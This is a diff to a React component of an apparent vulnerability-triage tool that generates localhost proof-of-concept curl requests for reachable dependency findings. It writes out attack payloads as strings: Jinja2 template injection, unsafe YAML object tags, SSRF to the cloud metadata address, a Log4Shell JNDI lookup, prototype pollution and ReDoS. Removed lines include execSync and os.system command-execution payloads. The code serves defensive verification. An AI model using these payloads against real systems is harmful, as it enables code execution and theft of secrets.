@@ -1,6 +1,8 @@
 import React, { useMemo, useState } from "react";
 import {
   Check,
+  ChevronDown,
+  ChevronUp,
   Copy,
   Cpu,
   FileCode2,
@@ -36,7 +38,35 @@ async function copyText(text: string): Promise<boolean> {
 export const Z3ProofInspector: React.FC<Z3ProofInspectorProps> = ({ finding }) => {
   const [copiedSmt, setCopiedSmt] = useState(false);
   const [copiedPoc, setCopiedPoc] = useState(false);
+  const [pocShell, setPocShell] = useState<"bash" | "powershell">("bash");
+  const [showSmt, setShowSmt] = useState(false);
   const { contract, proof } = finding;
+
+  const securityDangerSummary = useMemo(() => {
+    const pkg = contract.package.toLowerCase();
+    if (pkg === "jinja2") {
+      return "Unsanitized template injection enables Stored/Reflected XSS (<script>) and server-side Jinja2 expression evaluation exposing application objects.";
+    }
+    if (pkg === "lodash") {
+      return "Unsanitized _.template() compiles attacker-controlled JS expressions inside Node.js, exposing process.env secrets and arbitrary runtime execution.";
+    }
+    if (pkg === "pyyaml" || pkg === "gopkg.in/yaml.v2") {
+      return "Unsafe YAML deserialization allows arbitrary Python object instantiation / environment leakage or parser crashes via crafted YAML tags.";
+    }
+    if (pkg.includes("log4j")) {
+      return "Log4Shell (CVSS 10.0): untrusted ${jndi:...} strings logged by Log4j2 trigger outbound JNDI/LDAP lookups and remote class loading.";
+    }
+    if (pkg.includes("jackson")) {
+      return "Polymorphic Jackson deserialization with enableDefaultTyping() allows instantiating arbitrary gadget classes from JSON.";
+    }
+    if (pkg === "regex") {
+      return "Catastrophic backtracking (ReDoS) in unguarded Regex::new blocks worker threads with exponential CPU consumption.";
+    }
+    if (pkg === "requests" || pkg === "axios") {
+      return "Unvalidated outbound URLs enable Server-Side Request Forgery (SSRF) against internal cloud metadata or private VPC services.";
+    }
+    return contract.advisory_text;
+  }, [contract.package, contract.advisory_text]);
 
   const pocCurl = useMemo(() => {
     if (proof.solver_status !== "sat" || !proof.reachable_path) return null;
@@ -44,31 +74,92 @@ export const Z3ProofInspector: React.FC<Z3ProofInspectorProps> = ({ finding }) =
     const parts = routeRaw.split(" ");
     const method = parts.length > 1 ? parts[0] : "POST";
     const path = parts.length > 1 ? parts[1] : routeRaw;
+    const lang = proof.reachable_path.entrypoint.language;
+    const isJs = lang === "typescript" || lang === "javascript";
+    const port = isJs ? 3001 : lang === "go" ? 8090 : 8080;
+    const baseUrl = `http://127.0.0.1:${port}${path}`;
 
     const pkg = contract.package.toLowerCase();
-    let samplePayload: Record<string, string> = { input: "<untrusted_payload>" };
-    if (pkg === "jinja2") {
-      samplePayload = {
-        template_str: "<script>alert('XSS')</script> Hello {{ customer_name }}",
-        customer_name: "Alice",
-      };
-    } else if (pkg === "lodash") {
-      samplePayload = {
-        layout: "${global.process.mainModule.require('child_process').execSync('id')}",
-        tenant: "demo",
-      };
-    } else if (pkg === "pyyaml") {
-      samplePayload = {
-        raw_yaml: "!!python/object/apply:os.system ['id']",
-      };
-    } else if (pkg === "requests" || pkg === "axios") {
-      samplePayload = {
-        target_url: "http://169.254.169.254/latest/meta-data/iam/security-credentials/",
-      };
+    const bashSq = (s: string) => `'${s.replace(/'/g, `'\\''`)}'`;
+
+    // Python FastAPI routes use query parameters for scalar args (+ JSON body for dict payload)
+    if (lang === "python") {
+      if (pkg === "jinja2") {
+        // Tests both XSS (<script>) and server-side Jinja object introspection (cycler.__init__.__globals__ canary)
+        const tpl =
+          "template_str=<script>alert(document.domain)</script> {{ cycler.__init__.__globals__.os.name }}";
+        const cust = "customer_name=Alice";
+        return pocShell === "bash"
+          ? `curl -s -G -X ${method} "${baseUrl}" \\\n  --data-urlencode ${bashSq(tpl)} \\\n  --data-urlencode ${bashSq(cust)}`
+          : `curl.exe -s -G -X ${method} "${baseUrl}" --data-urlencode "${tpl}" --data-urlencode "${cust}"`;
+      }
+      if (pkg === "pyyaml") {
+        const paramName = path.includes("apply-manifest")
+          ? "manifest_yaml"
+          : "raw_yaml";
+        const yamlPayload = `${paramName}=!!python/object/apply:os.getenv [PATH]`;
+        return pocShell === "bash"
+          ? `curl -s -G -X ${method} "${baseUrl}" \\\n  --data-urlencode ${bashSq(yamlPayload)}`
+          : `curl.exe -s -G -X ${method} "${baseUrl}" --data-urlencode "${yamlPayload}"`;
+      }
+      if (pkg === "requests") {
+        const urlParam = path.includes("cluster-event")
+          ? "callback_url"
+          : "target_url";
+        const ssrfUrl = `${baseUrl}?${urlParam}=http://169.254.169.254/latest/meta-data/`;
+        const bodyJson = '{"event":"ssrf-canary"}';
+        return pocShell === "bash"
+          ? `curl -s -X ${method} "${ssrfUrl}" \\\n  -H "Content-Type: application/json" \\\n  -d ${bashSq(bodyJson)}`
+          : `'${bodyJson}' | curl.exe -s -X ${method} "${ssrfUrl}" -H "Content-Type: application/json" -d "@-"`;
+      }
     }
 
-    return `curl -X ${method} http://localhost:8080${path} \\\n  -H "Content-Type: application/json" \\\n  -d '${JSON.stringify(samplePayload)}'`;
-  }, [proof.solver_status, proof.reachable_path, contract.package]);
+    if (lang === "java" && pkg.includes("log4j")) {
+      const payload = "userPayload=${jndi:ldap://127.0.0.1:1389/triagegraph-canary}";
+      return pocShell === "bash"
+        ? `curl -s -G -X ${method} "${baseUrl}" \\\n  --data-urlencode ${bashSq(payload)}`
+        : `curl.exe -s -G -X ${method} "${baseUrl}" --data-urlencode "${payload}"`;
+    }
+
+    if (lang === "go" && pkg.includes("yaml")) {
+      const yamlForm = "yaml_payload=!!str canary_probe";
+      return pocShell === "bash"
+        ? `curl -s -X ${method} "${baseUrl}" \\\n  --data-urlencode ${bashSq(yamlForm)}`
+        : `curl.exe -s -X ${method} "${baseUrl}" --data-urlencode "${yamlForm}"`;
+    }
+
+    if (lang === "rust" && pkg === "regex") {
+      const redosPayload = JSON.stringify({ pattern: "^(a+)+$" });
+      return pocShell === "bash"
+        ? `curl -s -X ${method} "${baseUrl}" \\\n  -H "Content-Type: application/json" \\\n  -d ${bashSq(redosPayload)}`
+        : `'${redosPayload}' | curl.exe -s -X ${method} "${baseUrl}" -H "Content-Type: application/json" -d "@-"`;
+    }
+
+    let samplePayload: Record<string, unknown> = { input: "<untrusted_payload>" };
+    if (pkg === "lodash") {
+      if (path.includes("merge")) {
+        samplePayload = { __proto__: { polluted: true } };
+      } else {
+        // Non-destructive probe showing Node.js runtime & env exposure via _.template
+        samplePayload = {
+          layout: "node=${process.version};platform=${process.platform};envKeys=${Object.keys(process.env).length}",
+          tenant: "demo",
+        };
+      }
+    } else if (pkg === "axios") {
+      samplePayload = {
+        url: "http://169.254.169.254/latest/meta-data/",
+        event: {},
+      };
+    } else if (pkg === "handlebars") {
+      samplePayload = { template: "{{#with this}}{{constructor.name}}{{/with}}" };
+    }
+
+    const jsonStr = JSON.stringify(samplePayload);
+    return pocShell === "bash"
+      ? `curl -s -X ${method} "${baseUrl}" \\\n  -H "Content-Type: application/json" \\\n  -d ${bashSq(jsonStr)}`
+      : `'${jsonStr.replace(/'/g, "''")}' | curl.exe -s -X ${method} "${baseUrl}" -H "Content-Type: application/json" -d "@-"`;
+  }, [proof.solver_status, proof.reachable_path, contract.package, pocShell]);
 
   const plainExplanation = useMemo(() => {
     if (finding.verdict === "REACHABLE") {
@@ -216,27 +307,61 @@ export const Z3ProofInspector: React.FC<Z3ProofInspectorProps> = ({ finding }) =
 
             {pocCurl && (
               <div className="rounded-xl border border-rose-500/30 bg-[#050811] overflow-hidden">
-                <div className="px-3 py-2 border-b border-rose-500/20 flex items-center justify-between bg-rose-950/20">
+                <div className="px-3 py-2 border-b border-rose-500/20 flex flex-wrap items-center justify-between gap-2 bg-rose-950/20">
                   <div className="flex items-center gap-2 text-[11px] font-mono text-rose-200">
-                    <Terminal className="h-3.5 w-3.5 text-rose-400" />
-                    Reproducible Proof-of-Concept Request (From Z3 Witness)
+                    <Terminal className="h-3.5 w-3.5 text-rose-400" aria-hidden="true" />
+                    Security Verification Probe (Benign Non-Destructive PoC)
                   </div>
-                  <button
-                    onClick={async () => {
-                      if (await copyText(pocCurl)) {
-                        setCopiedPoc(true);
-                        setTimeout(() => setCopiedPoc(false), 1600);
-                      }
-                    }}
-                    className="inline-flex items-center gap-1 text-[11px] font-mono text-rose-200 hover:text-white px-2 py-0.5 rounded bg-slate-900 border border-rose-500/30 cursor-pointer"
-                  >
-                    {copiedPoc ? <Check className="h-3 w-3 text-emerald-400" /> : <Copy className="h-3 w-3" />}
-                    {copiedPoc ? "Copied PoC" : "Copy curl"}
-                  </button>
+                  <div className="flex items-center gap-1.5">
+                    <div
+                      role="group"
+                      aria-label="Shell syntax"
+                      className="inline-flex rounded bg-slate-900 border border-rose-500/30 p-0.5 text-[10px] font-mono"
+                    >
+                      <button
+                        type="button"
+                        onClick={() => setPocShell("bash")}
+                        className={`px-2 py-0.5 rounded cursor-pointer ${
+                          pocShell === "bash"
+                            ? "bg-rose-500/25 text-white font-semibold"
+                            : "text-slate-400 hover:text-slate-200"
+                        }`}
+                      >
+                        Bash
+                      </button>
+                      <button
+                        type="button"
+                        onClick={() => setPocShell("powershell")}
+                        className={`px-2 py-0.5 rounded cursor-pointer ${
+                          pocShell === "powershell"
+                            ? "bg-rose-500/25 text-white font-semibold"
+                            : "text-slate-400 hover:text-slate-200"
+                        }`}
+                      >
+                        PowerShell
+                      </button>
+                    </div>
+                    <button
+                      onClick={async () => {
+                        if (await copyText(pocCurl)) {
+                          setCopiedPoc(true);
+                          setTimeout(() => setCopiedPoc(false), 1600);
+                        }
+                      }}
+                      className="inline-flex items-center gap-1 text-[11px] font-mono text-rose-200 hover:text-white px-2 py-0.5 rounded bg-slate-900 border border-rose-500/30 cursor-pointer"
+                    >
+                      {copiedPoc ? <Check className="h-3 w-3 text-emerald-400" /> : <Copy className="h-3 w-3" />}
+                      {copiedPoc ? "Copied PoC" : "Copy curl"}
+                    </button>
+                  </div>
                 </div>
                 <pre className="p-3 text-[11px] font-mono text-rose-100 overflow-x-auto leading-5">
                   {pocCurl}
                 </pre>
+                <div className="px-3 py-2 border-t border-rose-500/20 bg-rose-950/15 text-[11px] text-rose-200/85">
+                  <strong className="font-semibold text-rose-200">Security Impact:</strong>{" "}
+                  {securityDangerSummary}
+                </div>
               </div>
             )}
           </div>
@@ -267,13 +392,22 @@ export const Z3ProofInspector: React.FC<Z3ProofInspectorProps> = ({ finding }) =
           </div>
         )}
 
-        {/* SMT-LIB2 Formula Viewer */}
+        {/* SMT-LIB2 Formula Viewer (Collapsible) */}
         <div className="rounded-xl border border-slate-800 bg-[#050811] overflow-hidden">
-          <div className="px-3 py-2 border-b border-slate-800 flex items-center justify-between bg-slate-900/60">
-            <div className="flex items-center gap-2 text-[11px] font-mono text-slate-300">
+          <div className="px-3 py-2 flex items-center justify-between bg-slate-900/60">
+            <button
+              type="button"
+              onClick={() => setShowSmt((v) => !v)}
+              className="flex items-center gap-2 text-[11px] font-mono text-slate-300 hover:text-white cursor-pointer"
+            >
               <FileCode2 className="h-3.5 w-3.5 text-cyan-400" />
-              Machine-Checkable SMT-LIB2 Proof Script
-            </div>
+              <span>SMT-LIB2 Formal Proof Script</span>
+              {showSmt ? (
+                <ChevronUp className="h-3.5 w-3.5 text-slate-400" />
+              ) : (
+                <ChevronDown className="h-3.5 w-3.5 text-slate-400" />
+              )}
+            </button>
             <button
               onClick={async () => {
                 if (await copyText(proof.smt2_formula)) {
@@ -287,9 +421,11 @@ export const Z3ProofInspector: React.FC<Z3ProofInspectorProps> = ({ finding }) =
               {copiedSmt ? "Copied" : "Copy SMT2"}
             </button>
           </div>
-          <pre className="p-3 text-[11px] font-mono text-slate-300 overflow-x-auto max-h-[250px] leading-relaxed">
-            {proof.smt2_formula}
-          </pre>
+          {showSmt && (
+            <pre className="p-3 border-t border-slate-800 text-[11px] font-mono text-slate-300 overflow-x-auto max-h-[250px] leading-relaxed">
+              {proof.smt2_formula}
+            </pre>
+          )}
         </div>
       </div>
     </div>
